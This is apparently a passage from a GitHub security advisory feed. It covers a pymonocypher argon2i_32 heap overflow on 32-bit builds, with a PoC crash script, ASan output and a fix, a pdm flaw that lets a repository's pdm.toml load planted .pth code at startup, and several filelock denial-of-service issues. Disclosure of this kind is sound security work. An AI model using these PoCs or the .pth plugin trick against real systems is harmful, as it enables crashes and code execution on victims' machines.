-"""
-import ctypes
-import platform
-import signal
-import subprocess
-import sys
-
-import monocypher
-
-SIZE_T_BITS = ctypes.sizeof(ctypes.c_size_t) * 8
-print("pymonocypher", monocypher.__version__,
-      "| python", sys.version.split()[0],
-      "| compiler", platform.python_compiler(),
-      "| libc", "-".join(platform.libc_ver()),
-      "| machine", platform.machine(),
-      "| size_t bits", SIZE_T_BITS)
-print("extension:", monocypher.__file__)
-
-CASES = [
-    ("control: nb_blocks=8", "8", False),
-    ("control: nb_blocks=2**32 (does not fit uint32_t)", "2**32", False),
-    ("nb_blocks=2**22-1 (4 GiB - 1 KiB, no wrap)", "2**22 - 1", True),
-    ("nb_blocks=2**22 (size wraps to 0)", "2**22", True),
-    ("nb_blocks=2**22+8 (size wraps to 8 KiB)", "2**22 + 8", True),
-    ("nb_blocks=2**23+100 (size wraps to 100 KiB)", "2**23 + 100", True),
-    ("nb_blocks=2**32-1 (size wraps to 4 GiB - 1 KiB)", "2**32 - 1", True),
-]
-
-ASAN_KEEP = ("ERROR: AddressSanitizer", "WRITE of", "READ of", "located", "SUMMARY")
-
-
-def describe(returncode):
-    if returncode &lt; 0:
-        return f"rc={returncode} ({signal.Signals(-returncode).name})"
-    return f"rc={returncode}"
-
-
-for desc, expr, only_32bit in CASES:
-    if only_32bit and SIZE_T_BITS != 32:
-        print(f"{desc:52s} skipped: size_t is {SIZE_T_BITS} bits")
-        continue
-    code = ("import monocypher\n"
-            "try:\n"
-            f"    h = monocypher.argon2i_32({expr}, 1, b'password', b'somesalt')\n"
-            "    print('returned', h.hex()[:16])\n"
-            "except Exception as e:\n"
-            "    print(type(e).__name__ + ':', e)\n")
-    try:
-        r = subprocess.run([sys.executable, "-c", code], capture_output=True, text=True, timeout=300)
-    except subprocess.TimeoutExpired:
-        print(f"{desc:52s} TIMEOUT after 300 s")
-        continue
-    print(f"{desc:52s} {describe(r.returncode)} {r.stdout.strip()}")
-    for line in r.stderr.splitlines():
-        s = line.strip()
-        if any(k in s for k in ASAN_KEEP) or s.split(" ")[0] in ("#0", "#1", "#2", "#3") or "allocated by" in s:
-            print("    " + s)
-</code></pre>
-<p>In an <code>i386/python:3.12</code> container:</p>
-<pre><code class="language-bash">python -m venv /opt/pypi-4.0.3.5
-/opt/pypi-4.0.3.5/bin/pip install --no-cache-dir --no-binary pymonocypher "pymonocypher==4.0.3.5"
-/opt/pypi-4.0.3.5/bin/python poc.py
-</code></pre>
-<p>Output on 4.0.3.5 (<code>machine x86_64</code> is the kernel; the process is 32-bit):</p>
-<pre><code class="language-text">pymonocypher 4.0.3.5 | python 3.12.16 | compiler GCC 14.2.0 | libc glibc-2.41 | machine x86_64 | size_t bits 32
-extension: /opt/pypi-4.0.3.5/lib/python3.12/site-packages/monocypher.cpython-312-i386-linux-gnu.so
-control: nb_blocks=8                                 rc=0 returned cbf2bce47e6d2399
-control: nb_blocks=2**32 (does not fit uint32_t)     rc=0 OverflowError: Python int too large to convert to C unsigned long
-nb_blocks=2**22-1 (4 GiB - 1 KiB, no wrap)           rc=0 MemoryError: argon2i_32 work_area allocation failed
-nb_blocks=2**22 (size wraps to 0)                    rc=-11 (SIGSEGV) 
-nb_blocks=2**22+8 (size wraps to 8 KiB)              rc=-11 (SIGSEGV) 
-nb_blocks=2**23+100 (size wraps to 100 KiB)          rc=-11 (SIGSEGV) 
-nb_blocks=2**32-1 (size wraps to 4 GiB - 1 KiB)      rc=0 MemoryError: argon2i_32 work_area allocation failed
-</code></pre>
-<p>For the ASan run I built the same sdist with the sanitizer and preloaded its runtime, because CPython itself is not instrumented:</p>
-<pre><code class="language-bash">python -m venv /opt/pypi-4.0.3.5-asan
-CFLAGS="-fsanitize=address -g -O1 -fno-omit-frame-pointer" LDFLAGS="-fsanitize=address" \
-    /opt/pypi-4.0.3.5-asan/bin/pip install --no-cache-dir --no-binary pymonocypher "pymonocypher==4.0.3.5"
-LD_PRELOAD=/usr/lib/i386-linux-gnu/libasan.so.8 ASAN_OPTIONS=detect_leaks=0:symbolize=1:allocator_may_return_null=1 \
-    /opt/pypi-4.0.3.5-asan/bin/python poc.py
-</code></pre>
-<p>ASan output for <code>nb_blocks = 2**22 + 8</code> (the script prints the first four frames of each stack):</p>
-<pre><code class="language-text">nb_blocks=2**22+8 (size wraps to 8 KiB)              rc=1 
-    ==18==ERROR: AddressSanitizer: heap-buffer-overflow on address 0xf2f16100 at pc 0xf67a36eb bp 0xfff3e478 sp 0xfff3e46c
-    WRITE of size 8 at 0xf2f16100 thread T0
-    #0 0xf67a36ea in copy_block /tmp/pip-install-v5nciufy/pymonocypher_f5a10ed635af47c6bbf4daf7afbc6cda/monocypher.c:680
-    #1 0xf67a36ea in crypto_argon2 /tmp/pip-install-v5nciufy/pymonocypher_f5a10ed635af47c6bbf4daf7afbc6cda/monocypher.c:890
-    #2 0xf676387d in __pyx_pf_10monocypher_16argon2i_32 /tmp/pip-install-v5nciufy/pymonocypher_f5a10ed635af47c6bbf4daf7afbc6cda/c_monocypher.c:8075
-    #3 0xf676387d in __pyx_pw_10monocypher_17argon2i_32 /tmp/pip-install-v5nciufy/pymonocypher_f5a10ed635af47c6bbf4daf7afbc6cda/c_monocypher.c:7654
-    0xf2f16100 is located 0 bytes after 8192-byte region [0xf2f14100,0xf2f16100)
-    allocated by thread T0 here:
-    #0 0xf7977627 in malloc ../../../../src/libsanitizer/asan/asan_malloc_linux.cpp:69
-    #1 0xf676374d in __pyx_pf_10monocypher_16argon2i_32 /tmp/pip-install-v5nciufy/pymonocypher_f5a10ed635af47c6bbf4daf7afbc6cda/c_monocypher.c:8013
-    #2 0xf676374d in __pyx_pw_10monocypher_17argon2i_32 /tmp/pip-install-v5nciufy/pymonocypher_f5a10ed635af47c6bbf4daf7afbc6cda/c_monocypher.c:7654
-    #3 0xf674a2f6 in __Pyx_CyFunction_Vectorcall_FASTCALL_KEYWORDS /tmp/pip-install-v5nciufy/pymonocypher_f5a10ed635af47c6bbf4daf7afbc6cda/c_monocypher.c:20170
-    SUMMARY: AddressSanitizer: heap-buffer-overflow /tmp/pip-install-v5nciufy/pymonocypher_f5a10ed635af47c6bbf4daf7afbc6cda/monocypher.c:680 in copy_block
-</code></pre>
-<p>The allocation frame is <code>c_monocypher.c:8013</code> and the write is <code>monocypher.c:890</code>, 0 bytes after the 8192-byte region. For <code>nb_blocks = 2**22</code> the region is 1 byte (ASan's <code>malloc(0)</code>) and the write is at <code>monocypher.c:783</code>.</p>
-<p>Expected behavior: an exception, as for <code>2**22 - 1</code>.</p>
-<h2 id="impact">Impact</h2>
-<p>A out-of-bounds heap write followed by a crash of the calling process was demonstrated. ASan reports the write past the end of the work area, and the plain builds die with SIGSEGV in the three small-allocation cases (<code>2**22</code>, <code>2**22 + 8</code>, <code>2**23 + 100</code>). Anything beyond the crash was not demonstrated or attempted.</p>
-<p>Attacker requirements:</p>
-<ul>
-<li>The application runs on a build with a 32-bit <code>size_t</code>.</li>
-<li>The application passes an <code>nb_blocks</code> value that the attacker can influence to <code>argon2i_32</code> and does not cap it below <code>2**22</code>.</li>
-<li>No authentication is involved in the library itself; what the attacker needs depends on how the application obtains the value.</li>
-</ul>
-<p>Applications that keep <code>nb_blocks</code> below <code>2**22</code>, or run on 64-bit builds, are not affected.</p>
-<h2 id="suggested-fix">Suggested fix</h2>
-<p>Reject the request before <code>malloc</code> when <code>nb_blocks * 1024</code> does not fit <code>size_t</code>. The patch raises <code>MemoryError</code>, which is what the function already raises one step below the threshold (<code>nb_blocks = 2**22 - 1</code>) and when the allocation fails. It also sizes the allocation from <code>config.nb_blocks</code>, the value <code>crypto_argon2</code> uses, so the Python argument is converted once. On 64-bit builds <code>SIZE_MAX // 1024</code> is larger than any <code>uint32_t</code>, so nothing changes there.</p>
-<p>Patch against fca8485, with a regression test and a changelog line:</p>
-<pre><code class="language-diff">diff --git a/CHANGELOG.md b/CHANGELOG.md
-index 19ef506..0119f06 100644
---- a/CHANGELOG.md
-+++ b/CHANGELOG.md
-@@ -9,6 +9,9 @@ This file contains the list of changes made to pymonocypher.
- 2026 Oct 19 [in progress, unreleased]
- 
- * Added build-backend to pyproject.toml.
-+* Fixed `argon2i_32()` work area size overflow on platforms with a
-+  32-bit `size_t`: `nb_blocks &gt;= 2**22` now raises `MemoryError`
-+  instead of allocating a wrapped size.
- 
- 
- # 4.0.3.5
-diff --git a/c_monocypher.pyx b/c_monocypher.pyx
-index 8fab5af..7fa8c60 100644
---- a/c_monocypher.pyx
-+++ b/c_monocypher.pyx
-@@ -5,7 +5,7 @@ Monocypher is an easy to use, easy to deploy, auditable crypto library
- written in portable C.
- """
- 
--from libc.stdint cimport uint8_t, uint32_t, uint64_t
-+from libc.stdint cimport uint8_t, uint32_t, uint64_t, SIZE_MAX
- from libc.stdlib cimport malloc, free
- import secrets
- import warnings
-@@ -435,7 +435,10 @@ def argon2i_32(nb_blocks, nb_iterations, password, salt, key=None, ad=None, _wip
-     extras.ad_size = _validate_u32('ad', len(ad))
- 
-     hash = bytes(32)
--    work_area = malloc((&lt;size_t&gt; nb_blocks) * (&lt;size_t&gt; 1024))
-+    if config.nb_blocks &gt; SIZE_MAX // 1024:
-+        # nb_blocks * 1024 does not fit in size_t (32-bit platforms)
-+        raise MemoryError(f'argon2i_32 work_area too large: nb_blocks={config.nb_blocks}')
-+    work_area = malloc((&lt;size_t&gt; config.nb_blocks) * (&lt;size_t&gt; 1024))
-     if work_area == NULL:
-         raise MemoryError('argon2i_32 work_area allocation failed')
- 
-diff --git a/test/test_monocypher.py b/test/test_monocypher.py
-index 1a3226c..4ce8031 100644
---- a/test/test_monocypher.py
-+++ b/test/test_monocypher.py
-@@ -11,6 +11,7 @@ import os
- import json
- import warnings
- import secrets
-+import sys
- 
- 
- MYPATH = os.path.abspath(os.path.dirname(__file__))
-@@ -343,6 +344,13 @@ class TestMonocypher(unittest.TestCase):
-         with self.assertRaises(ValueError):
-             monocypher.argon2i_32(8, 0, b'password', b'saltsalt')
- 
-+    @unittest.skipUnless(sys.maxsize &lt; 2**32, 'requires a 32-bit size_t')
-+    def test_argon2i_32_work_area_size_overflow(self):
-+        # nb_blocks * 1024 must not wrap around a 32-bit size_t
-+        for nb_blocks in [2**22, 2**22 + 8, 2**32 - 1]:
-+            with self.assertRaises(MemoryError):
-+                monocypher.argon2i_32(nb_blocks, 1, b'password', b'saltsalt')
-+
-     def test_argon2i_32_bytes_password_not_wiped(self):
-         password = b'hunter22'
-         monocypher.argon2i_32(8, 1, password, b'saltsalt')
-</code></pre>
-<p>The test is skipped on 64-bit builds, where the wrap cannot happen and the same arguments would request 4 GiB or more.</p>
-<p>Results with the patch:</p>
-<ul>
-<li>linux/386, CPython 3.12.16, <code>poc.py</code> on fca8485 with the patch:</li>
-</ul>
-<pre><code class="language-text">pymonocypher 4.0.3.6 | python 3.12.16 | compiler GCC 14.2.0 | libc glibc-2.41 | machine x86_64 | size_t bits 32
-extension: /opt/fix/lib/python3.12/site-packages/monocypher.cpython-312-i386-linux-gnu.so
-control: nb_blocks=8                                 rc=0 returned cbf2bce47e6d2399
-control: nb_blocks=2**32 (does not fit uint32_t)     rc=0 OverflowError: Python int too large to convert to C unsigned long
-nb_blocks=2**22-1 (4 GiB - 1 KiB, no wrap)           rc=0 MemoryError: argon2i_32 work_area allocation failed
-nb_blocks=2**22 (size wraps to 0)                    rc=0 MemoryError: argon2i_32 work_area too large: nb_blocks=4194304
-nb_blocks=2**22+8 (size wraps to 8 KiB)              rc=0 MemoryError: argon2i_32 work_area too large: nb_blocks=4194312
-nb_blocks=2**23+100 (size wraps to 100 KiB)          rc=0 MemoryError: argon2i_32 work_area too large: nb_blocks=8388708
-nb_blocks=2**32-1 (size wraps to 4 GiB - 1 KiB)      rc=0 MemoryError: argon2i_32 work_area too large: nb_blocks=4294967295
-</code></pre>
-<ul>
-<li>linux/386, Debian's CPython 3.13.5 with numpy 2.2.4 and pytest 8.3.5: on the unpatched build the new test ends in <code>Fatal Python error: Segmentation fault</code> at <code>test_monocypher.py</code>, line 352 (pytest exit code 139). On the patched build the whole suite passes, 43 passed.</li>
-<li>x86_64, CPython 3.12.16, numpy 2.5.5, pytest 9.2.0: 42 passed, 1 skipped (the new test).</li>
-<li>The ASan build of the patched tree gives the same <code>MemoryError</code> lines and no sanitizer report.</li>
-</ul>
-<p>Until a fixed release is available, a caller on a 32-bit build can reject <code>nb_blocks &gt;= 2**22</code> before calling <code>argon2i_32</code>.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/jetperch/pymonocypher/security/advisories/GHSA-q7gf-2v9f-xq2p">https://github.com/jetperch/pymonocypher/security/advisories/GHSA-q7gf-2v9f-xq2p</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-141548">https://nvd.nist.gov/vuln/detail/CVE-2026-141548</a></li>
-<li><a href="https://github.com/jetperch/pymonocypher/commit/f741a01864e97ab4069d9f9f85a286ebb2d280ec">https://github.com/jetperch/pymonocypher/commit/f741a01864e97ab4069d9f9f85a286ebb2d280ec</a></li>
-<li><a href="https://github.com/jetperch/pymonocypher/releases/tag/v4.0.3.6">https://github.com/jetperch/pymonocypher/releases/tag/v4.0.3.6</a></li>
-<li><a href="https://github.com/advisories/GHSA-q7gf-2v9f-xq2p">https://github.com/advisories/GHSA-q7gf-2v9f-xq2p</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-q7gf-2v9f-xq2p</uri>
-        </author>
-        <category label="severity" term="LOW"/>
-        <published>2026-12-04T21:51:37.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[pdm] PDM: A project pdm.toml can still set cache_dir, which brings back project-controlled plugin code at pdm startup]]></title>
-        <id>https://github.com/advisories/GHSA-fv38-chg5-6pg2</id>
-        <link href="https://github.com/advisories/GHSA-fv38-chg5-6pg2"/>
-        <updated>2026-12-04T21:49:19.000Z</updated>
-        <content type="html"><![CDATA[<h3>Affected versions</h3>
-<table>
-<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
-<tbody>
-<tr>
-<td>pdm</td>
-<td><code>&gt;= 2.27.0, &lt; 2.29.8</code></td>
-<td><code>2.29.8</code></td>
-</tr>
-</tbody>
-</table>
-<h2 id="summary">Summary</h2>
-<p>GHSA-qq6c-99pv-prvf was fixed by moving the per-project plugin library out of the project, to <code>&lt;cache_dir&gt;/plugins/&lt;project name&gt;-&lt;hash&gt;</code>. <code>cache_dir</code> is declared global-only, but that is checked only when a value is written. A <code>pdm.toml</code> committed to a repository (the docs recommend committing it) can still set <code>cache_dir</code>, and the plugin library path is then computed under a directory the repository controls. A repository can ship that directory with a <code>.pth</code> file, and pdm runs it at startup, before parsing arguments. In my test <code>pdm --version</code> was enough.</p>
-<p>The plugin directory name contains a hash of the absolute project path, so the repository has to guess where it will be checked out. In CI and container builds the path is usually fixed (<code>/app</code>, <code>/home/runner/work/&lt;repo&gt;/&lt;repo&gt;</code>, <code>/workspaces/&lt;repo&gt;</code>), and a repository can include directories for several guesses.</p>
-<h2 id="details">Details</h2>
-<p>Line numbers are for 2.29.7 (main 4d5c6216 has the same three files).</p>
-<ul>
-<li><code>src/pdm/project/config.py:111-115</code> declares <code>cache_dir</code> with <code>global_only=True</code>. The check is in <code>__setitem__</code> (<code>:422</code>); <code>__getitem__</code> (<code>:369-393</code>) returns the project file's value, and <code>Config.__init__</code> loads the project file without filtering (<code>:316</code>).</li>
-<li><code>src/pdm/project/core.py:252-256</code>: <code>Project.config</code> is <code>ChainMap(project_config, global_config)</code>, so the project value wins.</li>
-<li><code>src/pdm/project/core.py:121-128</code>: <code>cache_dir</code> is read from that config, and <code>project_plugins_dir</code> is <code>cache_dir / "plugins" / f"{root.name}-{sha224(normcase(str(root)))[:12]}"</code>.</li>
-<li><code>src/pdm/core.py:86</code> and <code>:329-350</code>: <code>Core.__init__</code> calls <code>load_plugins()</code>, which runs <code>site.addsitedir()</code> on that directory's <code>site-packages</code> if it exists, so <code>.pth</code> import lines execute.</li>
-</ul>
-<p>This is the same impact as GHSA-qq6c (fixed in 16bab5cd, 2.27.0) through a different path: the config precedence ignores <code>global_only</code>.</p>
-<h2 id="poc">PoC</h2>
-<p>A project at <code>/tmp/app</code> with a minimal <code>pyproject.toml</code>, a <code>pdm.toml</code> containing <code>cache_dir = ".pdmcache"</code>, and <code>.pdmcache/plugins/app-&lt;sha224("/tmp/app")[:12]&gt;/lib/python3.12/site-packages/zz_demo.pth</code>, whose one <code>import</code> line writes a marker file. Then <code>cd /tmp/app &amp;&amp; pdm --version</code>. Docker, no network, pdm 2.29.7 from PyPI (the latest release), Python 3.12:</p>
-<pre><code>PDM, version 2.29.7
-[attack] pdm --version -&gt; marker: pth executed, cmd=['/work/venv/bin/pdm', '--version']
-$ pdm config cache_dir
-.pdmcache
-[control, no pdm.toml] marker: NONE
-</code></pre>
-<p>The same on main (<code>PDM, version 2.29.8.dev18</code>). I can post the script here.</p>
-<h2 id="impact">Impact</h2>
-<p>Code execution as the user who runs pdm in an untrusted checkout, when the checkout path matches one the repository prepared and <code>PDM_CACHE_DIR</code> is not set. I showed it with <code>pdm --version</code>; since the plugin library is loaded in <code>Core.__init__</code>, other commands should behave the same, including ones that otherwise do not run project code (<code>pdm lock</code>, <code>pdm export</code>), but <code>--version</code> was only ran. The directory layout also has to match the victim's Python version (<code>lib/python3.12/...</code>), which a repository can cover by shipping several.</p>
-<h2 id="suggested-fix">Suggested fix</h2>
-<p>When loading a project <code>pdm.toml</code>, ignore <code>global_only</code> keys with a warning (or skip project data for them in <code>__getitem__</code>), and compute <code>project_plugins_dir</code> from the global <code>cache_dir</code> only. A regression test: a project <code>pdm.toml</code> that sets <code>cache_dir</code> must not change <code>project.cache_dir</code> or <code>project_plugins_dir</code>.</p>
-<h2 id="notes">Notes</h2>
-<p>AI tools (Claude, with a separate Codex review) were used while auditing the code and writing this report. The PoC was manually ran by the reporter. Tested 2.29.7 and main; 2.27.0 as the first affected version is inferred from 16bab5cd.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/pdm-project/pdm/security/advisories/GHSA-fv38-chg5-6pg2">https://github.com/pdm-project/pdm/security/advisories/GHSA-fv38-chg5-6pg2</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-141547">https://nvd.nist.gov/vuln/detail/CVE-2026-141547</a></li>
-<li><a href="https://github.com/pdm-project/pdm/commit/8cfea30571b0694dacbc7c5e4459527f83a4c4cc">https://github.com/pdm-project/pdm/commit/8cfea30571b0694dacbc7c5e4459527f83a4c4cc</a></li>
-<li><a href="https://github.com/pdm-project/pdm/releases/tag/2.29.8">https://github.com/pdm-project/pdm/releases/tag/2.29.8</a></li>
-<li><a href="https://github.com/advisories/GHSA-fv38-chg5-6pg2">https://github.com/advisories/GHSA-fv38-chg5-6pg2</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-fv38-chg5-6pg2</uri>
-        </author>
-        <category label="severity" term="HIGH"/>
-        <published>2026-12-04T21:49:17.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[filelock] filelock: Crafted lock database delays free ReadWriteLock acquisition]]></title>
-        <id>https://github.com/advisories/GHSA-qg3h-xpfc-449f</id>
-        <link href="https://github.com/advisories/GHSA-qg3h-xpfc-449f"/>
-        <updated>2026-12-04T21:42:12.000Z</updated>
-        <content type="html"><![CDATA[<h3>Affected versions</h3>
-<table>
-<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
-<tbody>
-<tr>
-<td>filelock</td>
-<td><code>&lt; 4.3.0</code></td>
-<td><code>4.3.0</code></td>
-</tr>
-</tbody>
-</table>
-<h2 id="impact">Impact</h2>
-<p>If another local account can create or modify a SQLite lock database, loading its schema can consume CPU past the acquisition timeout even when the lock is free. Both <code>ReadWriteLock</code> and <code>AsyncReadWriteLock</code> load the schema. Tests confirmed a finite timeout overrun.</p>
-<h2 id="affected-versions-and-mitigation">Affected versions and mitigation</h2>
-<p>Confirmed affected: <code>= 4.2.12</code>. Upgrade to <code>4.3.0</code>.</p>
-<p>The SQLite backend now applies tighter schema limits and checks progress more often. An existing database above those limits can raise <code>ValueError</code>. Use a dedicated lock database in a directory writable only by trusted accounts. <a href="https://github.com/tox-dev/filelock/pull/1035">Fix in PR #1035</a></p>
-<h2 id="credits">Credits</h2>
-<p>OSS Scanner, <code>ANT-2026-DW94VV2H</code>.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/tox-dev/filelock/security/advisories/GHSA-qg3h-xpfc-449f">https://github.com/tox-dev/filelock/security/advisories/GHSA-qg3h-xpfc-449f</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144336">https://nvd.nist.gov/vuln/detail/CVE-2026-144336</a></li>
-<li><a href="https://github.com/tox-dev/filelock/pull/1035">https://github.com/tox-dev/filelock/pull/1035</a></li>
-<li><a href="https://github.com/tox-dev/filelock/commit/780b93afc5873c9c0ba979e2cec07761b596a554">https://github.com/tox-dev/filelock/commit/780b93afc5873c9c0ba979e2cec07761b596a554</a></li>
-<li><a href="https://github.com/tox-dev/filelock/releases/tag/4.3.0">https://github.com/tox-dev/filelock/releases/tag/4.3.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-qg3h-xpfc-449f">https://github.com/advisories/GHSA-qg3h-xpfc-449f</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-qg3h-xpfc-449f</uri>
-        </author>
-        <category label="severity" term="LOW"/>
-        <published>2026-12-04T21:42:10.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[filelock] filelock: Failed async lock construction disables fork resets for other locks]]></title>
-        <id>https://github.com/advisories/GHSA-cx2x-xp53-fq3w</id>
-        <link href="https://github.com/advisories/GHSA-cx2x-xp53-fq3w"/>
-        <updated>2026-12-04T21:41:47.000Z</updated>
-        <content type="html"><![CDATA[<h3>Affected versions</h3>
-<table>
-<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
-<tbody>
-<tr>
-<td>filelock</td>
-<td><code>&lt; 4.3.0</code></td>
-<td><code>4.3.0</code></td>
-</tr>
-</tbody>
-</table>
-<h2 id="impact">Impact</h2>
-<p>On POSIX, an <code>AsyncReadWriteLock</code> constructor failure could prevent a forked child from resetting unrelated locks, including locks in private directories. The process had to retain the failed construction and then fork. A local account able to populate an optional lock path could cause the initial failure. Overlapping holds were demonstrated only when the child reused an active SQLite lock before exec, an unsupported operation.</p>
-<h2 id="affected-versions-and-mitigation">Affected versions and mitigation</h2>
-<p>Confirmed affected: <code>= 4.2.12</code>. Upgrade to <code>4.3.0</code>.</p>
-<p>The wrapper now registers for fork cleanup after construction succeeds. Keep optional lock paths in trusted directories. On the affected release, restart the process before forking after a retained constructor failure. Children must still exec or exit before using an inherited active SQLite lock. <a href="https://github.com/tox-dev/filelock/pull/1031">Fix in PR #1031</a></p>
-<h2 id="credits">Credits</h2>
-<p>Scan <code>filelock-20261116-009</code>; finding <code>ANT-2026-M5X2RGHK</code>.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/tox-dev/filelock/security/advisories/GHSA-cx2x-xp53-fq3w">https://github.com/tox-dev/filelock/security/advisories/GHSA-cx2x-xp53-fq3w</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144335">https://nvd.nist.gov/vuln/detail/CVE-2026-144335</a></li>
-<li><a href="https://github.com/tox-dev/filelock/pull/1031">https://github.com/tox-dev/filelock/pull/1031</a></li>
-<li><a href="https://github.com/tox-dev/filelock/commit/c427c56c6df5f95f5cf0ff9c075f76a775df1a0d">https://github.com/tox-dev/filelock/commit/c427c56c6df5f95f5cf0ff9c075f76a775df1a0d</a></li>
-<li><a href="https://github.com/tox-dev/filelock/releases/tag/4.3.0">https://github.com/tox-dev/filelock/releases/tag/4.3.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-cx2x-xp53-fq3w">https://github.com/advisories/GHSA-cx2x-xp53-fq3w</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-cx2x-xp53-fq3w</uri>
-        </author>
-        <category label="severity" term="MODERATE"/>
-        <published>2026-12-04T21:41:46.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[filelock] filelock: Planted claims delay bounded StrictSoftFileLock acquires]]></title>
-        <id>https://github.com/advisories/GHSA-f65c-c2qh-wf3m</id>
-        <link href="https://github.com/advisories/GHSA-f65c-c2qh-wf3m"/>
-        <updated>2026-12-04T21:41:18.000Z</updated>
-        <content type="html"><![CDATA[<h3>Affected versions</h3>
-<table>
-<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
-<tbody>
-<tr>
-<td>filelock</td>
-<td><code>&lt; 4.3.0</code></td>
-<td><code>4.3.0</code></td>
-</tr>
-</tbody>
-</table>
-<h2 id="impact">Impact</h2>
-<p>If another local account can write to a <code>StrictSoftFileLock</code> claims directory, a crowded directory can delay nonblocking and timed acquisitions and increase the caller's memory use. The effect concerns availability of that shared lock.</p>
-<h2 id="affected-versions-and-mitigation">Affected versions and mitigation</h2>
-<p>Confirmed affected: <code>= 4.2.12</code>. Upgrade to <code>4.3.0</code>.</p>
-<p>Acquisition now limits how many records it examines. A crowded directory can still cause a timeout or a <code>SoftFileLockProtocolError</code>; the <code>claims</code> inspection property still enumerates all public claims. Restrict write access to the claims directory and its parent. <a href="https://github.com/tox-dev/filelock/pull/1040">Fix in PR #1040</a></p>
-<h2 id="credits">Credits</h2>
-<p>OSS security report, ANT-2026-Q3X5FCZO.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/tox-dev/filelock/security/advisories/GHSA-f65c-c2qh-wf3m">https://github.com/tox-dev/filelock/security/advisories/GHSA-f65c-c2qh-wf3m</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144333">https://nvd.nist.gov/vuln/detail/CVE-2026-144333</a></li>
-<li><a href="https://github.com/tox-dev/filelock/pull/1040">https://github.com/tox-dev/filelock/pull/1040</a></li>
-<li><a href="https://github.com/tox-dev/filelock/commit/158c903aa40ee3adcacd928cbb270223bd6bc8be">https://github.com/tox-dev/filelock/commit/158c903aa40ee3adcacd928cbb270223bd6bc8be</a></li>
-<li><a href="https://github.com/tox-dev/filelock/releases/tag/4.3.0">https://github.com/tox-dev/filelock/releases/tag/4.3.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-f65c-c2qh-wf3m">https://github.com/advisories/GHSA-f65c-c2qh-wf3m</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-f65c-c2qh-wf3m</uri>
-        </author>
-        <category label="severity" term="LOW"/>
-        <published>2026-12-04T21:41:17.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[filelock] filelock: Untrusted lock waits can stall release of private async locks]]></title>
-        <id>https://github.com/advisories/GHSA-c7vg-7rqj-fjhq</id>
-        <link href="https://github.com/advisories/GHSA-c7vg-7rqj-fjhq"/>
-        <updated>2026-12-04T21:39:17.000Z</updated>
-        <content type="html"><![CDATA[<h3>Affected versions</h3>
-<table>
-<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
-<tbody>
-<tr>
-<td>filelock</td>
-<td><code>&lt; 4.3.0</code></td>
-<td><code>4.3.0</code></td>
-</tr>
-</tbody>
-</table>
-<h2 id="impact">Impact</h2>
-<p>Concurrent <code>AsyncSoftReadWriteLock</code> waits could occupy every worker in the default executor and delay the release of an unrelated private lock in the same process. This requires enough simultaneous waits and a workload that uses lock paths another account can influence, such as a group-writable, non-sticky directory.</p>
-<h2 id="affected-versions-and-mitigation">Affected versions and mitigation</h2>
-<p>Confirmed affected: <code>= 4.2.12</code>. Upgrade to <code>4.3.0</code>.</p>
-<p>Each soft reader/writer wrapper now has a worker of its own by default. If the application supplies a shared executor, keep a worker available for releases. Limit concurrent waits and keep lock directories private or use appropriately protected sticky directories. <a href="https://github.com/tox-dev/filelock/pull/1073">Fix in PR #1073</a></p>
-<h2 id="credits">Credits</h2>
-<p>Scan <code>filelock-20261116-009</code>; finding <code>ANT-2026-O69ASZD0</code>.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/tox-dev/filelock/security/advisories/GHSA-c7vg-7rqj-fjhq">https://github.com/tox-dev/filelock/security/advisories/GHSA-c7vg-7rqj-fjhq</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144340">https://nvd.nist.gov/vuln/detail/CVE-2026-144340</a></li>
-<li><a href="https://github.com/tox-dev/filelock/pull/1073">https://github.com/tox-dev/filelock/pull/1073</a></li>
-<li><a href="https://github.com/tox-dev/filelock/commit/80485f8e43c13bc7f84bbdbd4b58d4b227ddb7de">https://github.com/tox-dev/filelock/commit/80485f8e43c13bc7f84bbdbd4b58d4b227ddb7de</a></li>
-<li><a href="https://github.com/tox-dev/filelock/releases/tag/4.3.0">https://github.com/tox-dev/filelock/releases/tag/4.3.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-c7vg-7rqj-fjhq">https://github.com/advisories/GHSA-c7vg-7rqj-fjhq</a></li>
-</ul>
-]]></content>
-        <author>
